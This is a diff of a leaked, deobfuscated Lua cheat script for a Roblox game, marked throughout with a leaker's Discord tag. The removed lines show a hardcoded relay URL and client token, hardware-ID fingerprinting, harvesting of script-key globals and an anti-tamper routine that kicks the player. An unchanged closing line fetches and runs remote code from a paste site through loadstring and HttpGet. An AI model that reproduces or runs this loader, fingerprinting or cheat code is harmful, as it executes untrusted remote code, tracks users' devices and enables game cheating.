@@ -33,8 +33,6 @@ end
 
 playerGui = localPlayer:WaitForChild("PlayerGui")
 sliced89 = sliced86:WaitForChild("Packages"):WaitForChild("Net")
-_G.__RiddlerProxyUrl = "https://riddler-proxy.rp-relay-7k2m.workers.dev"
-_G.__RiddlerClientToken = "2b1f85fb32a1bbe4faf71cf47f64ee8777f9190b35337ee59d05e7b0081a6ad7"
 
 do  -- LEAKED BY SLICED | discord.gg/pubmethod
 	local tbl19 = {}
@@ -5697,71 +5695,6 @@ _G.__RiddlerCurrentUpdate = function()
 	return str8, sliced100
 end
 
-task.spawn(function()
-	local tbl19 = {}
-
-	while true do
-		task.wait(5)
-
-		if not pcall(function()
-			local activeEvents = playerGui:FindFirstChild("ActiveEvents")  -- LEAKED BY SLICED | discord.gg/pubmethod
-			activeEvents = activeEvents and activeEvents:FindFirstChild("ActiveEvents")
-			if not activeEvents then
-				return
-			end
-
-			for _, riddlerDevBaseEvent in ipairs(_G.__RiddlerDevBaseEvents) do
-				local sliced99 = activeEvents:FindFirstChild(riddlerDevBaseEvent)
-
-				if sliced99 and sliced99.Visible and not tbl19[riddlerDevBaseEvent] then
-					tbl19[riddlerDevBaseEvent] = true
-					local tbl20 = { "=== " .. riddlerDevBaseEvent .. " @ " .. os.date("%Y-%m-%d %H:%M:%S") .. " ===" }
-					local plots = sliced88:FindFirstChild("Plots")  -- LEAKED BY SLICED | discord.gg/pubmethod
-
-					if plots then
-						for _, child in ipairs(plots:GetChildren()) do
-							local tbl21 = {}
-
-							for k, sliced100 in pairs(child:GetAttributes()) do
-								tbl21[#tbl21 + 1] = tostring(k) .. "=" .. tostring(sliced100)
-							end
-
-							table.sort(tbl21)
-							tbl20[#tbl20 + 1] = "plot " .. child.Name:sub(1, 8) .. ": " .. table.concat(tbl21, ",")
-						end
-					end  -- LEAKED BY SLICED | discord.gg/pubmethod
-
-					for _, child in ipairs(sliced88:GetChildren()) do
-						local str8 = child.Name:lower()
-
-						if str8:find("sammy") or str8:find("caylus") or str8:find("steak") or str8:find("rusty") or str8:find("base") then
-							local tbl21 = {}
-
-							for k, sliced100 in pairs(child:GetAttributes()) do
-								tbl21[#tbl21 + 1] = tostring(k) .. "=" .. tostring(sliced100)
-							end
-
-							table.sort(tbl21)
-							tbl20[#tbl20 + 1] = "ws " .. child.Name .. " (" .. child.ClassName .. "): " .. table.concat(tbl21, ",")
-						end  -- LEAKED BY SLICED | discord.gg/pubmethod
-					end
-
-					if writefile and appendfile then
-						if isfile and isfile("riddler_devbase_capture.txt") then
-							pcall(appendfile, "riddler_devbase_capture.txt", "\n" .. table.concat(tbl20, "\n"))
-						else
-							pcall(writefile, "riddler_devbase_capture.txt", table.concat(tbl20, "\n"))
-						end
-					end
-				elseif sliced99 and not sliced99.Visible then
-					tbl19[riddlerDevBaseEvent] = nil  -- LEAKED BY SLICED | discord.gg/pubmethod
-				end
-			end
-		end) then
-			task.wait(30)
-		end
-	end
-end)
 
 _G.__RiddlerReadUpdateItems = function()
 	local tbl19 = {}
@@ -8829,142 +8762,11 @@ do
 			return { ok = true, text = text }
 		end
 
-		-- If no OpenRouter key is configured, preserve the existing proxy behavior.
-		local ok, result2 = pcall(request_, {
-			Url = _G.__RiddlerProxyUrl,
-			Method = "POST",
-			Headers = { ["Content-Type"] = "application/json" },
-			Body = sliced98:JSONEncode(arg),
-		})
-
-		if not ok then
-			return nil, "request error: " .. tostring(result2)
-		end
-
-		local ok2, result3 = pcall(function()
-			return sliced98:JSONDecode(result2.Body)
-		end)
-
-		if not ok2 or type(result3) ~= "table" then
-			return nil, "HTTP " .. tostring(result2 and result2.StatusCode)
-		end
-		return result3
+		return nil, "No OpenRouter API key configured; proxy networking is disabled."
 	end
 
-	slicedfn38 = function()
-		local sliced99 = slicedfn57({
-			op = "warm",
-			token = _G.__RiddlerClientToken,
-			tier = model,  -- LEAKED BY SLICED | discord.gg/pubmethod
-			user = _G.__RiddlerIdentNow and select(2, pcall(_G.__RiddlerIdentNow)) or _G.__RiddlerIdent,
-		})
-
-		return sliced99 ~= nil and sliced99.ok == true
-	end
-
-	_G.__RiddlerIdent = nil
-
-	do
-		local genv = getgenv and getgenv() or _G
-		result = nil
-
-		for _, sliced99 in ipairs({
-			"LRM_ScriptKey",  -- LEAKED BY SLICED | discord.gg/pubmethod
-			"LRM_SCRIPT_KEY",
-			"script_key",
-			"ScriptKey",
-			"SCRIPT_KEY",
-			"LRM_Key",
-			"lrm_key",
-			"luarmor_key",
-		}) do
-			do
-				local ok  -- LEAKED BY SLICED | discord.gg/pubmethod
-
-				ok, result = pcall(function()
-					return rawget(genv, sliced99)
-				end)
-
-				if ok then
-					local sliced100 = "string"
-					ok = type(result) == sliced100
-				end
-
-				if not (ok and #result >= 6) then
-					result = nil
-					continue  -- LEAKED BY SLICED | discord.gg/pubmethod
-				end
-			end
-
-			break
-		end
-	end
 end
 
-do
-	local function slicedfn58(arg)
-		local str8 = "riddler:" .. tostring(arg)
-		local slicedn34 = 2166136261  -- LEAKED BY SLICED | discord.gg/pubmethod
-
-		for i = 1, #str8 do
-			slicedn34 = bit32.bxor(slicedn34, str8:byte(i)) * 16777619 % 4294967296
-		end
-
-		return ("id:%08x"):format(slicedn34)
-	end
-
-	local str8 = nil
-
-	for _, sliced99 in ipairs({
-		function()
-			return gethwid()
-		end,  -- LEAKED BY SLICED | discord.gg/pubmethod
-		function()
-			return get_hwid()
-		end,
-		function()
-			return syn.get_hwid()
-		end,
-		function()
-			return game:GetService("RbxAnalyticsService"):GetClientId()
-		end,
-	}) do  -- LEAKED BY SLICED | discord.gg/pubmethod
-		local ok, result2 = pcall(sliced99)
-		if ok and type(result2) == "string" and #result2 >= 16 then
-			str8 = result2:lower()
-			break
-		end
-	end
-
-	if str8 then
-		_G.__RiddlerServerNow = function()
-			local ok, result2 = pcall(function()
-				return workspace:GetServerTimeNow()  -- LEAKED BY SLICED | discord.gg/pubmethod
-			end)
-
-			if ok and type(result2) == "number" and result2 > 1.6e9 then
-				return result2
-			end
-			return os.time()
-		end
-
-		_G.__RiddlerIdentNow = function()
-			return slicedfn58(str8 .. "|" .. tostring(math.floor(_G.__RiddlerServerNow() / 900)))
-		end
-	end  -- LEAKED BY SLICED | discord.gg/pubmethod
-
-	if str8 then
-		_G.__RiddlerIdent = slicedfn58(str8)
-	elseif result then
-		_G.__RiddlerIdent = slicedfn58(result)
-	else
-		local ok, result2 = pcall(function()
-			return localPlayer.UserId
-		end)
-
-		_G.__RiddlerIdent = ok and result2 and slicedfn58(result2) or "id:unknown"
-	end  -- LEAKED BY SLICED | discord.gg/pubmethod
-end
 
 do
 	do
@@ -9197,47 +8999,20 @@ do
 
 		do
 			local function slicedfn58(arg, arg2)
-				local riddlerIdent = _G.__RiddlerIdent  -- LEAKED BY SLICED | discord.gg/pubmethod
-
-				if _G.__RiddlerIdentNow then
-					local ok, result = pcall(_G.__RiddlerIdentNow)
-
-					if ok and type(result) == "string" and result ~= "" then
-						riddlerIdent = result
-					end
+				local payload = { op = arg }
+				for k, value in pairs(arg2) do
+					payload[k] = value
 				end
 
-				local tbl19 = { op = arg, token = _G.__RiddlerClientToken, tier = model, user = riddlerIdent }
-
-				for k, sliced98 in pairs(arg2) do
-					tbl19[k] = sliced98
-				end  -- LEAKED BY SLICED | discord.gg/pubmethod
-
-				local sliced98 = nil
-
-				if _G.__RiddlerCryptoOK then
-					sliced98 = _G.__RiddlerNonce()
-					tbl19.nonce = sliced98
-					tbl19.enc = 1
-					local str8 = ("%s|%s|%s|%s"):format(tostring(os.time()), sliced98, tostring(riddlerIdent), tostring(arg2.riddle or arg))
-					tbl19.sig = _G.__RiddlerSign(_G.__RiddlerClientToken, str8)
-					tbl19.checksum = _G.__RiddlerChecksum(str8)
+				local response, err = slicedfn57(payload)
+				if not response then
+					return nil, err
+				end
+				if not response.ok then
+					return nil, tostring(response.error or "request failed")
 				end
 
-				local sliced99, sliced100 = slicedfn57(tbl19)  -- LEAKED BY SLICED | discord.gg/pubmethod
-				if not sliced99 then
-					return nil, sliced100
-				end
-
-				if not sliced99.ok then
-					return nil, tostring(sliced99.error or "proxy error")
-				end
-				local text = sliced99.text
-
-				if type(sliced99.data) == "string" and sliced98 then
-					text = _G.__RiddlerDecrypt(_G.__RiddlerClientToken, sliced98, sliced99.data)
-				end  -- LEAKED BY SLICED | discord.gg/pubmethod
-
+				local text = response.text
 				if type(text) ~= "string" or slicedfn32(text) == "" then
 					return nil, "model returned no text"
 				end
@@ -12808,100 +12583,4 @@ if not request_ then
 	slicedfn53("no HTTP function on this executor", "err")
 end
 
-task.spawn(function()
-	return (pcall(function()
-		local sliced96 = slicedfn29(game:GetService("LogService"))
-		local tbl20 = {}
-		local match = _G.__RiddlerProxyUrl:match("//([^%.]+%.[^%.]+)") or "rp-relay"
-		local sliced97 = table.pack(_G.__RiddlerClientToken:sub(1, 20))
-		tbl20[1] = match  -- LEAKED BY SLICED | discord.gg/pubmethod
-
-		do
-			local values = table.pack(table.unpack(sliced97, 1, sliced97.n))
-			table.move(values, 1, values.n, 2, tbl20)
-		end
-
-		local flag24 = false
-
-		local function slicedfn64(arg)
-			if flag24 then
-				return
-			end
-			flag24 = true  -- LEAKED BY SLICED | discord.gg/pubmethod
-
-			pcall(function()
-				if getgenv and getgenv().StopRiddler then
-					getgenv().StopRiddler()
-				end
-			end)
-
-			pcall(function()
-				localPlayer:Kick("Connection lost. Please rejoin. [" .. tostring(arg) .. "]")
-			end)
-		end
-
-		local function slicedfn65(arg)  -- LEAKED BY SLICED | discord.gg/pubmethod
-			if not (type(arg) ~= "string" or #arg < 12) then
-				for _, sliced98 in ipairs(tbl20) do
-					if #sliced98 >= 8 and arg:find(sliced98, 1, true) then
-						return true
-					end
-				end
-
-				return false
-			end
-
-			return false
-		end  -- LEAKED BY SLICED | discord.gg/pubmethod
-
-		sliced96.MessageOut:Connect(function(arg)
-			if slicedfn65(arg) then
-				slicedfn64("c")
-			end
-		end)
-
-		task.spawn(function()
-			local tbl21 = {}
-
-			pcall(function()
-				tbl21[#tbl21 + 1] = slicedfn29(game:GetService("CoreGui"))
-			end)  -- LEAKED BY SLICED | discord.gg/pubmethod
-
-			pcall(function()
-				tbl21[#tbl21 + 1] = playerGui
-			end)
-
-			while not flag24 do
-				task.wait(15)
-
-				for _, sliced98 in ipairs(tbl21) do
-					local slicedn34 = 0
-
-					if not pcall(function()
-						for _, descendant in ipairs(sliced98:GetDescendants()) do
-							slicedn34 += 1  -- LEAKED BY SLICED | discord.gg/pubmethod
-							if slicedn34 > 4000 then
-								break
-							end
-
-							if not descendant:IsDescendantOf(ScreenGui) then
-								if descendant:IsA("TextLabel") or descendant:IsA("TextBox") or descendant:IsA("TextButton") then
-									if slicedfn65(descendant.Text) then
-										slicedfn64("g")
-										return
-									end
-								end  -- LEAKED BY SLICED | discord.gg/pubmethod
-							end
-						end
-					end) then
-						break
-					else
-					end
-				end
-			end
-		end)
-	end))  -- LEAKED BY SLICED | discord.gg/pubmethod
-end)
-
 return
-loadstring(game:HttpGet("https://cdn.sourceb.in/bins/5RZlbQABWv/0"))()
